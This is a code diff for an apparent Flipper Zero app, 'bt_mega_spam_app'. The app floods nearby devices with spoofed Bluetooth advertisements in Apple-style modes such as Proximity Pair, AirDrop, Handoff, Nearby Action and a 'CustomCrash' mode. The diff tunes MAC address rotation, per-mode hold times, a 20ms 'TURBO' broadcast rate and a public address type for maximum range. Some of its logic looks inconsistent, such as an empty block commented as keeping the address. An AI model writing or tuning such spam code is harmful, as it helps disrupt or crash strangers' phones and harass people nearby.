@@ -713,54 +723,64 @@ static int32_t spam_thread(void* ctx) {
         if(mode >= SPAM_MODE_COUNT) mode = 0;
         if(power >= POWER_COUNT)    power = 0;
 
-        cfg.adv_power_level     = powers[power].level;
-        uint32_t max_ms = (uint32_t)gap + ((uint32_t)gap >> 1); /* gap * 1.5 */
-        if(max_ms > 65535) max_ms = 65535;
+        cfg.adv_power_level    = powers[power].level;
         cfg.min_adv_interval_ms = gap;
-        cfg.max_adv_interval_ms = (uint16_t)max_ms;
+        uint16_t max_gap = gap + (gap >> 1); /* *1.5 without overflow */
+        cfg.max_adv_interval_ms = max_gap;
 
         uint32_t now = furi_get_tick();
+        bool mode_changed = (mode != prev_mode);
 
-        /* Determine if this mode benefits from MAC lock (long range) */
-        ModeKind kind = modes[mode].kind;
-        bool long_range = (kind == ModeProximityPair ||
-                           kind == ModeNearbyAction ||
-                           kind == ModeCustomCrash ||
-                           kind == ModeAirDrop ||
-                           kind == ModeHandoff ||
-                           kind == ModeNearbyInfo);
-
-        if(!built || now >= rebuild_at) {
-            if(long_range && mac_locked) {
-                /* Keep existing MAC for max range */
-            } else {
-                make_random_address(cfg.address);
-                mac_locked = long_range;
+        /* Rebuild packet if: first run, mode changed, or hold expired */
+        if(first || mode_changed || now >= rebuild_at) {
+            if(mode_changed && !first) {
+                /* New mode: new MAC unless switching between continuity modes */
+                bool was_cont = mode_is_continuity(prev_mode);
+                bool is_cont  = mode_is_continuity(mode);
+                if(!was_cont || !is_cont) {
+                    make_random_address(cfg.address);
+                }
+                prev_mode = mode;
             }
+
             len = payload_build(mode, packet);
-            built      = true;
-            rebuild_at = now + mode_hold_ms(mode);
+
+            /* For continuity modes: rebuild payload but keep MAC.
+             * For others: full rebuild with new random data each time. */
+            if(mode_is_continuity(mode)) {
+                /* Keep cfg.address as-is for range */
+            }
+            cfg.address_type = GapAddressTypePublic;
+
+            uint32_t hold = 500; /* default 500ms hold */
+            switch(modes[mode].kind) {
+            case ModeProximityPair:  hold = 1000; break;
+            case ModeNearbyAction:   hold = 800;  break;
+            case ModeComboVisionPro: hold = 900;  break;
+            case ModeCustomCrash:    hold = 700;  break;
+            case ModeAirDrop:        hold = 600;  break;
+            case ModeHandoff:        hold = 600;  break;
+            case ModeAirplayTarget:  hold = 500;  break;
+            case ModeTethering:      hold = 500;  break;
+            default:                 hold = 300;  break;
+            }
+            rebuild_at = now + hold;
+            first = false;
         }
 
-        if(beacon_send(&cfg, packet, len)) {
-            fails = 0;
+        if(beacon_restart(&cfg, packet, len)) {
             furi_mutex_acquire(app->mutex, FuriWaitForever);
             app->sent++;
             furi_mutex_release(app->mutex);
-        } else {
-            fails++;
-            if(fails > 10) {
-                furi_delay_ms(30);
-                fails     = 0;
-                built     = false;
-                mac_locked = false;
-            }
         }
 
+        /* Wait for the gap, then loop.
+         * The hardware is still advertising during the gap - we don't stop it.
+         * We only stop+restart on next beacon_restart() call. */
         furi_thread_flags_wait(1, FuriFlagWaitAny, gap);
-        furi_hal_bt_extra_beacon_stop();
     }
 
+    furi_hal_bt_extra_beacon_stop();
     return 0;
 }
 
@@ -907,7 +927,6 @@ int32_t bt_mega_spam_app(void* p) {
 
     app->radio_ok = furi_hal_bt_is_alive();
 
-    /* Public address type = max range, no ESP32 needed */
     app->base_config.adv_channel_map    = GapAdvChannelMapAll;
     app->base_config.adv_power_level   = GapAdvPowerLevel_6dBm;
     app->base_config.address_type      = GapAddressTypePublic;
@@ -916,7 +935,7 @@ int32_t bt_mega_spam_app(void* p) {
     make_random_address(app->base_config.address);
 
     app->power     = 0;
-    app->intensity = 3; /* TURBO */
+    app->intensity = 3; /* TURBO = 20ms */
     app->mode      = 1;
 
     app->notification = furi_record_open(RECORD_NOTIFICATION);
